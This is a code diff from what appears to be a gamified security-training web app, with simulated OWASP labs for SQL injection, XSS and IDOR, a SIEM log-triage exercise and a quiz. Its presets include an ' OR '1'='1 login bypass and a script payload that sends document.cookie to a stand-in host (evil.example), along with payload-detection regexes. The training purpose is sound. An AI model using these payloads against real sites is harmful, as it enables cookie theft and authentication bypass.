+                <div><strong>Status:</strong> ${state.owasp.sqliExploited ? '✓ Bypass demonstrated' : '○ Exploit pending'} · ${state.owasp.sqliFixed ? '✓ Fix verified (+60 XP)' : '○ Fix verification pending'}</div>
+                <p>When input is concatenated into SQL text, quotes break out of the string literal and let attackers inject logic like <code class="font-mono">OR '1'='1</code>. Parameterized queries treat input strictly as data.</p>
+              </div>
+            </div>
+          </div>
+        `;
+      } else if (ui.owaspSub === 'xss') {
+        content = `
+          <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-4">
+              <div class="flex items-start justify-between gap-2">
+                <div>
+                  <span class="text-xs px-2 py-0.5 rounded border tint-warning">A03:2021 · Reflected XSS</span>
+                  <h2 class="text-base font-semibold mt-1.5">Search Results Renderer</h2>
+                </div>
+                <label class="flex items-center gap-2 text-xs font-medium cursor-pointer shrink-0">
+                  <input id="xss-safe" type="checkbox" ${ui.xssSafeMode ? 'checked' : ''} class="accent-[var(--success)] w-4 h-4" />
+                  <span>Output Encoding</span>
+                </label>
+              </div>
+              <p class="text-xs text-[var(--muted-foreground)] leading-relaxed">
+                <strong>Mission:</strong> Submit an HTML/script payload in vulnerable mode to see how it breaks out into executable DOM markup (safely simulated—no real JS executes). Then enable <strong>Output Encoding</strong> and re-test.
+              </p>
+              <label class="block text-xs space-y-1">
+                <span class="text-[var(--muted-foreground)]">Search query parameter <code class="font-mono">?q=</code></span>
+                <input id="xss-input" type="text" value="${escapeHtml(ui.xssInput)}" class="focus-ring w-full bg-[var(--content)] border border-[var(--border)] rounded-lg px-3 py-2 text-sm font-mono" />
+              </label>
+              <div class="flex flex-wrap gap-2">
+                <button type="button" id="xss-run" class="btn-primary focus-ring text-xs font-medium px-4 py-2 rounded-lg">Render Search</button>
+                <button type="button" id="xss-preset" class="btn-secondary focus-ring text-xs px-3 py-2 rounded-lg">Try &lt;script&gt; Payload</button>
+              </div>
+              ${ui.xssResult ? `
+                <div class="text-xs p-3 rounded-lg border ${ui.xssResult.tone} space-y-1">
+                  <div class="font-semibold">${escapeHtml(ui.xssResult.title)}</div>
+                  <div>${escapeHtml(ui.xssResult.detail)}</div>
+                </div>
+              ` : ''}
+            </div>
+
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-3">
+              <div class="flex items-center justify-between text-xs">
+                <span class="font-semibold">Simulated DOM Output</span>
+                <span class="px-2 py-0.5 rounded border ${ui.xssSafeMode ? 'tint-success' : 'tint-error'}">${ui.xssSafeMode ? 'textContent (Encoded)' : 'innerHTML (Raw)'}</span>
+              </div>
+              <div class="p-3 rounded-lg border border-[var(--card-border)] surface-code text-xs font-mono break-all">
+                ${ui.xssSafeMode
+                  ? `el.textContent = ${JSON.stringify(ui.xssInput)};\n// Browser renders harmless literal text:\nResults for: ${escapeHtml(ui.xssInput)}`
+                  : `el.innerHTML = "Results for: " + ${JSON.stringify(ui.xssInput)};`}
+              </div>
+              <div class="text-xs text-[var(--muted-foreground)] space-y-1.5">
+                <div><strong>Status:</strong> ${state.owasp.xssExploited ? '✓ Injection triggered' : '○ Test payload pending'} · ${state.owasp.xssFixed ? '✓ Encoding verified (+60 XP)' : '○ Fix verification pending'}</div>
+                <p>Pair context-aware output encoding (<code class="font-mono">textContent</code> / framework auto-escape) with a strict <code class="font-mono">Content-Security-Policy</code> header for defense-in-depth.</p>
+              </div>
+            </div>
+          </div>
+        `;
+      } else if (ui.owaspSub === 'idor') {
+        content = `
+          <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-4">
+              <div class="flex items-start justify-between gap-2">
+                <div>
+                  <span class="text-xs px-2 py-0.5 rounded border tint-warning">A01:2021 · Broken Access Control</span>
+                  <h2 class="text-base font-semibold mt-1.5">Invoice API Inspector (IDOR)</h2>
+                </div>
+                <label class="flex items-center gap-2 text-xs font-medium cursor-pointer shrink-0">
+                  <input id="idor-safe" type="checkbox" ${ui.idorSafeMode ? 'checked' : ''} class="accent-[var(--success)] w-4 h-4" />
+                  <span>Ownership Check</span>
+                </label>
+              </div>
+              <p class="text-xs text-[var(--muted-foreground)] leading-relaxed">
+                You are authenticated as <strong>tenant_alpha</strong> (owns invoice <code class="font-mono">1042</code>). <strong>Mission:</strong> Change the ID to another customer’s invoice (e.g., <code class="font-mono">1043</code> or <code class="font-mono">1044</code>), then enable <strong>Ownership Check</strong> and re-request.
+              </p>
+              <div class="flex items-center gap-2">
+                <span class="text-xs font-mono px-2 py-2 rounded-lg border border-[var(--card-border)] surface-subtle shrink-0">GET /api/v1/invoices/</span>
+                <input id="idor-id" type="text" value="${escapeHtml(ui.idorId)}" class="focus-ring w-24 bg-[var(--content)] border border-[var(--border)] rounded-lg px-3 py-2 text-sm font-mono tabular-nums" />
+                <button type="button" id="idor-run" class="btn-primary focus-ring text-xs font-medium px-3.5 py-2 rounded-lg shrink-0">Send</button>
+              </div>
+              <div class="flex flex-wrap gap-1.5 text-xs">
+                ${['1042', '1043', '1044'].map((id) => `
+                  <button type="button" data-idor-pick="${id}" class="px-2 py-1 rounded border border-[var(--card-border)] hover-surface font-mono">#${id}</button>
+                `).join('')}
+              </div>
+              <div class="text-xs text-[var(--muted-foreground)]">
+                <strong>Status:</strong> ${state.owasp.idorExploited ? '✓ Leak reproduced' : '○ Test another ID'} · ${state.owasp.idorFixed ? '✓ 403 block verified (+60 XP)' : '○ Fix verification pending'}
+              </div>
+            </div>
+
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-3">
+              <div class="flex items-center justify-between text-xs">
+                <span class="font-semibold">HTTP Response</span>
+                <span class="px-2 py-0.5 rounded border font-mono ${ui.idorResult ? ui.idorResult.badge : 'tint-muted'}">${ui.idorResult ? escapeHtml(ui.idorResult.status) : 'Waiting'}</span>
+              </div>
+              <pre class="p-3 rounded-lg border border-[var(--card-border)] surface-code text-xs font-mono whitespace-pre-wrap break-all leading-relaxed min-h-[150px]">${escapeHtml(ui.idorResult ? ui.idorResult.body : '// Click Send to issue the simulated API request')}</pre>
+              <div class="text-xs text-[var(--muted-foreground)]">
+                Never trust client-supplied IDs alone. Enforce <code class="font-mono">AND owner_tenant = session.tenant</code> on every server query.
+              </div>
+            </div>
+          </div>
+        `;
+      } else {
+        content = `
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-4">
+            <div class="flex flex-wrap items-start justify-between gap-2">
+              <div>
+                <span class="text-xs px-2 py-0.5 rounded border tint-warning">A02 / A05 · Code Review</span>
+                <h2 class="text-base font-semibold mt-1.5">Spot the 3 Vulnerable Lines</h2>
+                <p class="text-xs text-[var(--muted-foreground)] mt-0.5">Click the exact 3 lines containing security flaws (secrets, misconfiguration, weak cryptography).</p>
+              </div>
+              <span class="text-xs font-mono tabular-nums px-2 py-1 rounded border tint-muted">${ui.secretSelectedLines.length}/3 selected</span>
+            </div>
+
+            <div class="rounded-lg border border-[var(--card-border)] surface-code overflow-x-auto font-mono text-xs leading-relaxed py-2">
+              ${SECRET_CODE_LINES.map((ln) => {
+                const sel = ui.secretSelectedLines.includes(ln.n);
+                let cls = 'code-line clickable';
+                if (ui.secretChecked) {
+                  if (ln.vuln && sel) cls = 'code-line hit';
+                  else if (ln.vuln && !sel) cls = 'code-line miss';
+                  else if (!ln.vuln && sel) cls = 'code-line miss';
+                  else cls = 'code-line';
+                } else if (sel) cls = 'code-line selected';
+                return `
+                  <div class="${cls}" data-line="${ln.n}" role="button" tabindex="0">
+                    <span class="text-[var(--muted-foreground)] select-none w-5 text-right shrink-0">${ln.n}</span>
+                    <span class="whitespace-pre">${escapeHtml(ln.code)}</span>
+                  </div>
+                `;
+              }).join('')}
+            </div>
+
+            <div class="flex flex-wrap gap-2">
+              <button type="button" id="secret-check" class="btn-primary focus-ring text-xs font-medium px-4 py-2 rounded-lg">Submit Audit</button>
+              <button type="button" id="secret-reset" class="btn-secondary focus-ring text-xs px-3 py-2 rounded-lg">Clear Selection</button>
+            </div>
+
+            ${ui.secretChecked ? `
+              <div class="space-y-2 pt-1">
+                ${SECRET_CODE_LINES.filter((l) => l.vuln).map((l) => {
+                  const found = ui.secretSelectedLines.includes(l.n);
+                  return `
+                    <div class="text-xs p-3 rounded-lg border ${found ? 'tint-success' : 'tint-warning'}">
+                      <strong>Line ${l.n} (${found ? 'Found' : 'Missed'}):</strong> ${escapeHtml(l.reason)}
+                    </div>
+                  `;
+                }).join('')}
+              </div>
+            ` : ''}
+          </div>
+        `;
+      }
+
+      return `
+        <div class="view-enter space-y-4">
+          <div>
+            <h1 class="text-lg sm:text-xl font-semibold tracking-tight">OWASP Top 10 Sandbox</h1>
+            <p class="text-xs sm:text-sm text-[var(--muted-foreground)]">Safe, simulated exploitation and remediation labs for four high-impact web vulnerabilities.</p>
+          </div>
+          <div class="tab-strip flex items-center gap-2 overflow-x-auto pb-1">
+            ${subTabs.map((t) => `
+              <button type="button" data-owasp-sub="${t.id}" class="focus-ring text-xs font-medium px-3 py-1.5 rounded-lg border whitespace-nowrap ${
+                ui.owaspSub === t.id ? 'border-[var(--primary)] tint-primary' : t.done ? 'tint-success border' : 'border-[var(--card-border)] hover-surface'
+              }">${escapeHtml(t.label)}${t.done ? ' ✓' : ''}</button>
+            `).join('')}
+          </div>
+          ${content}
+        </div>
+      `;
+    }
+
+    function bindOwasp() {
+      document.querySelectorAll('[data-owasp-sub]').forEach((b) => {
+        b.addEventListener('click', () => { ui.owaspSub = b.dataset.owaspSub; render(); });
+      });
+
+      // SQLi
+      const su = document.getElementById('sqli-user');
+      const sp = document.getElementById('sqli-pass');
+      const ss = document.getElementById('sqli-safe');
+      if (su) su.addEventListener('input', () => { ui.sqliUser = su.value; });
+      if (sp) sp.addEventListener('input', () => { ui.sqliPass = sp.value; });
+      if (ss) ss.addEventListener('change', () => { ui.sqliSafeMode = ss.checked; render(); });
+      const sf = document.getElementById('sqli-fill');
+      if (sf) sf.addEventListener('click', () => { ui.sqliUser = 'admin'; ui.sqliPass = "' OR '1'='1"; render(); });
+      const sr = document.getElementById('sqli-run');
+      if (sr) sr.addEventListener('click', () => {
+        const combined = `${ui.sqliUser} ${ui.sqliPass}`;
+        const isInjection = /('\s*or\s*'?\d+'?\s*=\s*'?\d+|'\s*or\s+1\s*=\s*1|--|;\s*drop)/i.test(combined);
+        if (ui.sqliSafeMode) {
+          if (isInjection) {
+            ui.sqliResult = { tone: 'tint-success', title: 'Attack Blocked (401 Unauthorized)', detail: 'Prepared statement bound the payload as a literal string—no SQL logic was injected.' };
+            if (!state.owasp.sqliFixed) {
+              state.owasp.sqliFixed = true;
+              addXp(60, 'Verified SQLi parameterized fix', true);
+            }
+          } else {
+            ui.sqliResult = { tone: 'tint-muted', title: '401 Unauthorized', detail: 'Invalid username/password. Try testing a SQLi payload to verify the prepared statement blocks it.' };
+          }
+        } else {
+          if (isInjection) {
+            state.owasp.sqliExploited = true;
+            saveState();
+            ui.sqliResult = { tone: 'tint-error', title: 'AUTH BYPASSED! Logged in as admin (role: superuser)', detail: 'Because input was concatenated directly into SQL, the injected condition evaluated TRUE. Now toggle "Parameterized Fix" ON and re-run.' };
+            showToast('SQLi exploit reproduced! Now apply the fix.', 'warning');
+          } else {
+            ui.sqliResult = { tone: 'tint-muted', title: '401 Unauthorized', detail: 'No matching row found. Try clicking "Insert Payload" to test an injection.' };
+          }
+        }
+        render();
+      });
+
+      // XSS
+      const xi = document.getElementById('xss-input');
+      const xs = document.getElementById('xss-safe');
+      if (xi) xi.addEventListener('input', () => { ui.xssInput = xi.value; });
+      if (xs) xs.addEventListener('change', () => { ui.xssSafeMode = xs.checked; render(); });
+      const xpBtn = document.getElementById('xss-preset');
+      if (xpBtn) xpBtn.addEventListener('click', () => { ui.xssInput = '<script>fetch("https://evil.example/?c="+document.cookie)<\/script>'; render(); });
+      const xr = document.getElementById('xss-run');
+      if (xr) xr.addEventListener('click', () => {
+        const hasMarkup = /<\s*(script|img|svg|iframe|body|a)[^>]*>|on(error|load|click|mouseover)\s*=/i.test(ui.xssInput);
+        if (ui.xssSafeMode) {
+          if (hasMarkup) {
+            ui.xssResult = { tone: 'tint-success', title: 'XSS Neutralized!', detail: 'Output encoding turned HTML tags and event handlers into harmless inert text.' };
+            if (!state.owasp.xssFixed) {
+              state.owasp.xssFixed = true;
+              addXp(60, 'Verified XSS output encoding fix', true);
+            }
+          } else {
+            ui.xssResult = { tone: 'tint-muted', title: 'Rendered safely', detail: 'Enter an HTML/script payload to prove the encoding neutralizes it.' };
+          }
+        } else {
+          if (hasMarkup) {
+            state.owasp.xssExploited = true;
+            saveState();
+            ui.xssResult = { tone: 'tint-error', title: 'SIMULATED XSS TRIGGERED!', detail: 'In a real browser using innerHTML, your payload would execute arbitrary JS in the victim’s session. Toggle "Output Encoding" ON and re-test.' };
+            showToast('Reflected XSS reproduced in sandbox!', 'warning');
+          } else {
+            ui.xssResult = { tone: 'tint-muted', title: 'Plain text rendered', detail: 'No executable HTML/event handler detected. Try an <img onerror=...> or <script> payload.' };
+          }
+        }
+        render();
+      });
+
+      // IDOR
+      const idEl = document.getElementById('idor-id');
+      const idSafe = document.getElementById('idor-safe');
+      if (idEl) idEl.addEventListener('input', () => { ui.idorId = idEl.value.trim(); });
+      if (idSafe) idSafe.addEventListener('change', () => { ui.idorSafeMode = idSafe.checked; render(); });
+      document.querySelectorAll('[data-idor-pick]').forEach((b) => {
+        b.addEventListener('click', () => { ui.idorId = b.dataset.idorPick; render(); });
+      });
+      const idRun = document.getElementById('idor-run');
+      if (idRun) idRun.addEventListener('click', () => {
+        const invoices = {
+          '1042': { invoice_id: 1042, tenant: 'tenant_alpha', amount_usd: 1450, plan: 'Team' },
+          '1043': { invoice_id: 1043, tenant: 'tenant_globex', amount_usd: 28900, billing_email: 'cfo@globex-example.com', card_last4: '4491' },
+          '1044': { invoice_id: 1044, tenant: 'tenant_initech', amount_usd: 9400, billing_email: 'ap@initech-example.com', card_last4: '8820' },
+        };
+        const rec = invoices[ui.idorId];
+        if (!rec) {
+          ui.idorResult = { status: '404 Not Found', badge: 'tint-muted', body: JSON.stringify({ error: 'Invoice not found' }, null, 2) };
+        } else if (rec.tenant === 'tenant_alpha') {
+          ui.idorResult = { status: '200 OK', badge: 'tint-success', body: JSON.stringify(rec, null, 2) };
+        } else if (ui.idorSafeMode) {
+          ui.idorResult = { status: '403 Forbidden', badge: 'tint-success', body: JSON.stringify({ error: 'Forbidden: resource tenant does not match authenticated session (tenant_alpha)' }, null, 2) };
+          if (!state.owasp.idorFixed) {
+            state.owasp.idorFixed = true;
+            addXp(60, 'Verified IDOR ownership check', true);
+          }
+        } else {
+          state.owasp.idorExploited = true;
+          saveState();
+          ui.idorResult = { status: '200 OK (DATA LEAK!)', badge: 'tint-error', body: JSON.stringify(rec, null, 2) };
+          showToast('IDOR reproduced: leaked another tenant invoice!', 'warning');
+        }
+        render();
+      });
+
+      // Secret Code Audit
+      document.querySelectorAll('[data-line]').forEach((el) => {
+        const toggle = () => {
+          if (ui.secretChecked) return;
+          const n = Number(el.dataset.line);
+          const idx = ui.secretSelectedLines.indexOf(n);
+          if (idx >= 0) ui.secretSelectedLines.splice(idx, 1);
+          else if (ui.secretSelectedLines.length < 3) ui.secretSelectedLines.push(n);
+          else showToast('Max 3 lines — unselect one first.', 'warning');
+          render();
+        };
+        el.addEventListener('click', toggle);
+        el.addEventListener('keydown', (ev) => {
+          if (ev.key === 'Enter' || ev.key === ' ') { ev.preventDefault(); toggle(); }
+        });
+      });
+      const scCheck = document.getElementById('secret-check');
+      if (scCheck) scCheck.addEventListener('click', () => {
+        if (ui.secretSelectedLines.length === 0) { showToast('Click suspicious lines first.', 'warning'); return; }
+        ui.secretChecked = true;
+        const vulnLines = SECRET_CODE_LINES.filter((l) => l.vuln).map((l) => l.n);
+        const hits = ui.secretSelectedLines.filter((n) => vulnLines.includes(n)).length;
+        if (hits === 3 && !state.owasp.secretsDone) {
+          state.owasp.secretsDone = true;
+          addXp(60, 'Found all 3 vulnerable code lines', true);
+        } else if (!state.owasp.secretsDone) {
+          showToast(`Found ${hits}/3 vulnerable lines — review the notes below.`, 'warning');
+        }
+        render();
+      });
+      const scReset = document.getElementById('secret-reset');
+      if (scReset) scReset.addEventListener('click', () => { ui.secretSelectedLines = []; ui.secretChecked = false; render(); });
+    }
+
+    // =========================================================
+    // VIEW 5: SIEM LOG TRIAGE
+    // =========================================================
+    function renderSiem() {
+      const filtered = SIEM_LOGS.filter((l) => {
+        if (ui.siemSev !== 'ALL' && l.sev !== ui.siemSev) return false;
+        if (ui.siemSrc !== 'ALL' && l.src !== ui.siemSrc) return false;
+        return true;
+      });
+      const maliciousIds = SIEM_LOGS.filter((l) => l.malicious).map((l) => l.id);
+      const flagged = state.siem.flagged;
+
+      return `
+        <div class="view-enter space-y-5">
+          <div class="flex flex-wrap items-start justify-between gap-2">
+            <div>
+              <h1 class="text-lg sm:text-xl font-semibold tracking-tight">SIEM Log Triage — Operation Nightfall</h1>
+              <p class="text-xs sm:text-sm text-[var(--muted-foreground)]">Hunt and flag the <strong>5 malicious events</strong> representing brute force, impossible travel, execution, DNS tunneling, and exfiltration.</p>
+            </div>
+            <span class="text-xs font-mono tabular-nums px-2.5 py-1 rounded border ${state.siem.solved ? 'tint-success' : 'tint-muted'}">${flagged.length}/5 flagged</span>
+          </div>
+
+          <section class="bg-[var(--card)] border border-[var(--border)] rounded-xl overflow-hidden">
+            <!-- Filters -->
+            <div class="p-3 border-b border-[var(--border)] surface-subtle flex flex-wrap items-center justify-between gap-2">
+              <div class="flex flex-wrap items-center gap-2 text-xs">
+                <select id="siem-sev" class="focus-ring bg-[var(--content)] border border-[var(--border)] rounded-md px-2 py-1 text-xs">
+                  ${['ALL','INFO','WARN','CRITICAL'].map((v) => `<option value="${v}" ${ui.siemSev === v ? 'selected' : ''}>Severity: ${v}</option>`).join('')}
+                </select>
+                <select id="siem-src" class="focus-ring bg-[var(--content)] border border-[var(--border)] rounded-md px-2 py-1 text-xs">
+                  ${['ALL','AUTH','HTTP','DNS','EDR'].map((v) => `<option value="${v}" ${ui.siemSrc === v ? 'selected' : ''}>Source: ${v}</option>`).join('')}
+                </select>
+              </div>
+              <div class="flex items-center gap-2">
+                <button type="button" id="siem-reset" class="btn-secondary focus-ring text-xs px-2.5 py-1 rounded-md">Clear Flags</button>
+                <button type="button" id="siem-submit" class="btn-primary focus-ring text-xs font-medium px-3 py-1 rounded-md">Verify IOCs</button>
+              </div>
+            </div>
+
+            <!-- Log Rows -->
+            <div class="divide-y divide-[var(--card-border)]">
+              ${filtered.map((l) => {
+                const isFlagged = flagged.includes(l.id);
+                const sevTone = l.sev === 'CRITICAL' ? 'tint-error' : l.sev === 'WARN' ? 'tint-warning' : 'tint-muted';
+                let rowTone = isFlagged ? 'surface-subtle' : '';
+                if (state.siem.submitted) {
+                  if (l.malicious && isFlagged) rowTone = 'tint-success';
+                  else if (l.malicious && !isFlagged) rowTone = 'tint-warning';
+                  else if (!l.malicious && isFlagged) rowTone = 'tint-error';
+                }
+                return `
+                  <div data-log="${l.id}" role="button" tabindex="0" class="focus-ring px-3 sm:px-4 py-2.5 flex items-start gap-3 cursor-pointer hover-surface transition-colors ${rowTone}">
+                    <input type="checkbox" ${isFlagged ? 'checked' : ''} tabindex="-1" aria-label="Flag log ${l.id}" class="mt-1 accent-[var(--error)] w-3.5 h-3.5 pointer-events-none shrink-0" />
+                    <div class="min-w-0 flex-1 space-y-1">
+                      <div class="flex flex-wrap items-center gap-1.5 text-xs font-mono">
+                        <span class="text-[var(--muted-foreground)] tabular-nums">${escapeHtml(l.ts)}</span>
+                        <span class="px-1.5 py-0.5 rounded border ${sevTone}">${escapeHtml(l.sev)}</span>
+                        <span class="px-1.5 py-0.5 rounded border tint-muted">${escapeHtml(l.src)}</span>
+                        <span class="text-[var(--muted-foreground)]">${escapeHtml(l.host)}</span>
+                      </div>
+                      <div class="text-xs font-mono break-words leading-relaxed">${escapeHtml(l.msg)}</div>
+                      ${state.siem.submitted && l.malicious ? `<div class="text-xs font-medium pt-0.5">IOC: ${escapeHtml(l.ioc)}</div>` : ''}
+                      ${state.siem.submitted && !l.malicious && isFlagged ? `<div class="text-xs font-medium pt-0.5">False positive — benign operational traffic.</div>` : ''}
+                    </div>
+                  </div>
+                `;
+              }).join('')}
+            </div>
+
+            ${state.siem.submitted ? `
+              <div class="p-3.5 border-t border-[var(--border)] text-xs ${state.siem.solved ? 'tint-success' : 'tint-warning'}">
+                ${state.siem.solved
+                  ? 'All 5 malicious IOCs identified with zero false positives! Proceed to the containment sequence below.'
+                  : `You caught ${flagged.filter((id) => maliciousIds.includes(id)).length}/5 malicious events with ${flagged.filter((id) => !maliciousIds.includes(id)).length} false positive(s). Review the highlighted IOC notes above.`}
+              </div>
+            ` : ''}
+          </section>
+
+          <!-- Containment Ordering Exercise -->
+          <section class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div>
+                <h2 class="text-sm font-semibold">Incident Containment Sequence</h2>
+                <p class="text-xs text-[var(--muted-foreground)]">Click the 5 response steps in the safest operational order (1st to 5th).</p>
+              </div>
+              <button type="button" id="contain-clear" class="btn-secondary focus-ring text-xs px-2.5 py-1 rounded-md">Reset Order</button>
+            </div>
+            <div class="grid grid-cols-1 gap-2">
+              ${CONTAINMENT_STEPS.map((st) => {
+                const pos = ui.siemContainOrder.indexOf(st.id);
+                return `
+                  <button type="button" data-contain="${st.id}" class="focus-ring text-left p-3 rounded-lg border text-xs sm:text-sm flex items-center gap-3 ${pos >= 0 ? 'border-[var(--primary)] tint-primary' : 'border-[var(--card-border)] hover-surface'}">
+                    <span class="w-6 h-6 rounded-full border flex items-center justify-center text-xs font-mono shrink-0 ${pos >= 0 ? 'border-current font-bold' : 'border-[var(--border)] text-[var(--muted-foreground)]'}">${pos >= 0 ? pos + 1 : '·'}</span>
+                    <span>${escapeHtml(st.label)}</span>
+                  </button>
+                `;
+              }).join('')}
+            </div>
+            <div class="flex items-center gap-2 pt-1">
+              <button type="button" id="contain-check" class="btn-primary focus-ring text-xs font-medium px-4 py-2 rounded-lg" ${ui.siemContainOrder.length < 5 ? 'disabled' : ''}>Check Sequence</button>
+              ${state.siem.containmentDone ? `<span class="text-xs text-[var(--success)] font-medium">✓ Playbook order mastered</span>` : ''}
+            </div>
+            ${ui.siemContainFeedback ? `
+              <div class="text-xs p-3 rounded-lg border ${ui.siemContainFeedback.ok ? 'tint-success' : 'tint-warning'}">${escapeHtml(ui.siemContainFeedback.msg)}</div>
+            ` : ''}
+          </section>
+        </div>
+      `;
+    }
+
+    function bindSiem() {
+      const sev = document.getElementById('siem-sev');
+      const src = document.getElementById('siem-src');
+      if (sev) sev.addEventListener('change', () => { ui.siemSev = sev.value; render(); });
+      if (src) src.addEventListener('change', () => { ui.siemSrc = src.value; render(); });
+
+      document.querySelectorAll('[data-log]').forEach((row) => {
+        const toggle = () => {
+          const id = row.dataset.log;
+          const idx = state.siem.flagged.indexOf(id);
+          if (idx >= 0) state.siem.flagged.splice(idx, 1);
+          else state.siem.flagged.push(id);
+          state.siem.submitted = false;
+          saveState();
+          render();
+        };
+        row.addEventListener('click', toggle);
+        row.addEventListener('keydown', (ev) => {
+          if (ev.key === 'Enter' || ev.key === ' ') { ev.preventDefault(); toggle(); }
+        });
+      });
+
+      const rst = document.getElementById('siem-reset');
+      if (rst) rst.addEventListener('click', () => { state.siem.flagged = []; state.siem.submitted = false; saveState(); render(); });
+
+      const sub = document.getElementById('siem-submit');
+      if (sub) sub.addEventListener('click', () => {
+        const mal = SIEM_LOGS.filter((l) => l.malicious).map((l) => l.id);
+        const exact = mal.length === state.siem.flagged.length && mal.every((id) => state.siem.flagged.includes(id));
+        state.siem.submitted = true;
+        if (exact && !state.siem.solved) {
+          state.siem.solved = true;
+          addXp(80, 'Solved SIEM Nightfall IOC hunt', true);
+        } else {
+          saveState();
+        }
+        render();
+      });
+
+      document.querySelectorAll('[data-contain]').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          const id = btn.dataset.contain;
+          const idx = ui.siemContainOrder.indexOf(id);
+          if (idx >= 0) ui.siemContainOrder.splice(idx, 1);
+          else ui.siemContainOrder.push(id);
+          render();
+        });
+      });
+      const cc = document.getElementById('contain-clear');
+      if (cc) cc.addEventListener('click', () => { ui.siemContainOrder = []; ui.siemContainFeedback = null; render(); });
+
+      const chk = document.getElementById('contain-check');
+      if (chk) chk.addEventListener('click', () => {
+        const ok = CONTAINMENT_CORRECT_ORDER.every((id, i) => ui.siemContainOrder[i] === id);
+        if (ok) {
+          ui.siemContainFeedback = { ok: true, msg: 'Exact best-practice order: Isolate host -> Revoke tokens/creds -> Preserve evidence -> Block IOCs -> Post-incident review.' };
+          if (!state.siem.containmentDone) {
+            state.siem.containmentDone = true;
+            addXp(50, 'Mastered IR containment sequence', true);
+          }
+        } else {
+          ui.siemContainFeedback = { ok: false, msg: 'Close! Remember: stop active spread first (Isolate), cut attacker access (Revoke), secure logs/RAM (Preserve), block infrastructure (Block), and finally learn (Post-mortem).' };
+        }
+        render();
+      });
+    }
+
+    // =========================================================
+    // VIEW 6: READINESS ASSESSMENT QUIZ
+    // =========================================================
+    function renderQuiz() {
+      const answeredCount = Object.keys(state.quiz.answers).length;
+      const correctCount = QUIZ_QUESTIONS.filter((q) => state.quiz.answers[q.id] === q.answer).length;
+      const pct = Math.round((correctCount / QUIZ_QUESTIONS.length) * 100);
+
+      if (ui.quizReview || (state.quiz.completed && ui.quizIdx >= QUIZ_QUESTIONS.length)) {
+        // Domain breakdown
+        const domains = {};
+        QUIZ_QUESTIONS.forEach((q) => {
+          if (!domains[q.domain]) domains[q.domain] = { ok: 0, total: 0 };
+          domains[q.domain].total += 1;
+          if (state.quiz.answers[q.id] === q.answer) domains[q.domain].ok += 1;
+        });
+
+        return `
+          <div class="view-enter space-y-5">
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-5 sm:p-6 space-y-4">
+              <div class="flex flex-wrap items-center justify-between gap-3">
+                <div>
+                  <h1 class="text-xl font-semibold">Assessment Summary</h1>
+                  <p class="text-sm text-[var(--muted-foreground)]">Score: <strong class="text-[var(--foreground)] tabular-nums">${correctCount}/${QUIZ_QUESTIONS.length} (${pct}%)</strong> · Best: <span class="tabular-nums">${state.quiz.bestPct}%</span></p>
+                </div>
+                <button type="button" id="quiz-retake" class="btn-primary focus-ring text-xs font-medium px-4 py-2 rounded-lg inline-flex items-center gap-1.5">${icon('refresh', 13)} Retake Assessment</button>
+              </div>
+              <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-3 pt-2">
+                ${Object.entries(domains).map(([name, d]) => {
+                  const dp = Math.round((d.ok / d.total) * 100);
+                  return `
+                    <div class="p-3 rounded-lg border border-[var(--card-border)] surface-subtle space-y-1.5">
+                      <div class="flex justify-between text-xs"><span class="font-medium">${escapeHtml(name)}</span><span class="font-mono tabular-nums">${d.ok}/${d.total}</span></div>
+                      <div class="h-1.5 rounded-full bg-[var(--border)] overflow-hidden">
+                        <div class="h-full rounded-full" style="width:${dp}%; background:${dp >= 75 ? 'var(--success)' : dp >= 50 ? 'var(--warning)' : 'var(--error)'};"></div>
+                      </div>
+                    </div>
+                  `;
+                }).join('')}
+              </div>
+            </div>
+
+            <div class="space-y-3">
+              ${QUIZ_QUESTIONS.map((q, i) => {
+                const chosen = state.quiz.answers[q.id];
+                const ok = chosen === q.answer;
+                return `
+                  <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 space-y-1.5 text-xs">
+                    <div class="flex items-center justify-between gap-2">
+                      <span class="font-semibold">Q${i + 1} · ${escapeHtml(q.domain)}</span>
+                      <span class="px-1.5 py-0.5 rounded border ${ok ? 'tint-success' : 'tint-error'}">${ok ? 'Correct' : 'Review'}</span>
+                    </div>
+                    <p class="text-sm">${escapeHtml(q.prompt)}</p>
+                    <div class="text-[var(--muted-foreground)]">Correct answer: <strong class="text-[var(--foreground)]">${escapeHtml(q.options[q.answer])}</strong></div>
+                    <div class="text-[var(--muted-foreground)] leading-relaxed">${escapeHtml(q.explain)}</div>
+                  </div>
+                `;
+              }).join('')}
+            </div>
+          </div>
+        `;
+      }
+
+      const q = QUIZ_QUESTIONS[ui.quizIdx];
+      const selected = state.quiz.answers[q.id];
+      const revealed = selected !== undefined;
+
+      return `
+        <div class="view-enter max-w-3xl mx-auto space-y-4">
+          <div class="flex flex-wrap items-center justify-between gap-2">
+            <div>
+              <h1 class="text-lg sm:text-xl font-semibold tracking-tight">Cyber Readiness Assessment</h1>
+              <p class="text-xs sm:text-sm text-[var(--muted-foreground)]">12 scenario-based questions across core security domains.</p>
+            </div>
+            <span class="text-xs font-mono tabular-nums px-2.5 py-1 rounded border tint-muted">${answeredCount}/${QUIZ_QUESTIONS.length} answered</span>
+          </div>
+
+          <!-- Step indicator strip -->
+          <div class="flex gap-1 overflow-x-auto pb-1">
+            ${QUIZ_QUESTIONS.map((item, i) => {
+              const ans = state.quiz.answers[item.id];
+              const isCur = i === ui.quizIdx;
+              let bg = 'var(--border)';
+              if (ans !== undefined) bg = ans === item.answer ? 'var(--success)' : 'var(--error)';
+              return `<button type="button" data-qidx="${i}" aria-label="Question ${i + 1}" class="h-2 flex-1 min-w-[16px] rounded-full transition-all" style="background:${bg}; opacity:${isCur ? '1' : '0.6'}; transform:${isCur ? 'scaleY(1.4)' : 'none'};"></button>`;
